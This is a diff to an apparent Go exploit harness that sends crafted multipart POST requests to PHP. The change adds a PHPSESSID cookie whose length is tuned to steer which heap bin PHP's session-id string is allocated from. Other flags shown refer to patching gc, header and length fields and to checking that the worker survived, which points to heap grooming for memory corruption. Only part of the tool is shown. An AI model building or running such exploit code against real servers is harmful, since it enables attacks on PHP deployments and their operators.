@@ -207,10 +207,20 @@ func buildB(c config, boundary string) string {
 }
 
 func request(body, boundary, path string) string {
-	return "POST " + path + " HTTP/1.1\r\nHost: x\r\nContent-Type: multipart/form-data; boundary=" +
+	hdr := ""
+	if sidLen > 0 {
+		hdr = "Cookie: PHPSESSID=" + strings.Repeat("0", sidLen) + "\r\n"
+	}
+	return "POST " + path + " HTTP/1.1\r\nHost: x\r\n" + hdr +
+		"Content-Type: multipart/form-data; boundary=" +
 		boundary + "\r\nContent-Length: " + fmt.Sprint(len(body)) +
 		"\r\nConnection: keep-alive\r\n\r\n" + body
 }
+
+// sidLen is the supplied session-id length; PHP copies the cookie token into a
+// zend_string whose chunk size is sidLen+25, so it decides which bin PS(id)
+// is served from.
+var sidLen int
 
 func main() {
 	c := config{}
@@ -245,6 +255,7 @@ func main() {
 	flag.IntVar(&c.bTailV, "btv", 8, "B: trailing field value length")
 	flag.IntVar(&c.bFile, "bfile", 0, "B: file part content length (0 disables)")
 	flag.IntVar(&c.bFName, "bfn", 8, "B: file part name length")
+	flag.IntVar(&sidLen, "sidlen", 0, "supplied Cookie PHPSESSID length (0 = none, PHP generates)")
 	flag.IntVar(&c.bHdr, "bhdr", 1, "B: 1 = patch gc+h+len, 0 = patch only len")
 	flag.StringVar(&c.dump, "dump", "", "write B response here")
 	flag.BoolVar(&c.check, "check", false, "GET before and after B to show the worker survived")
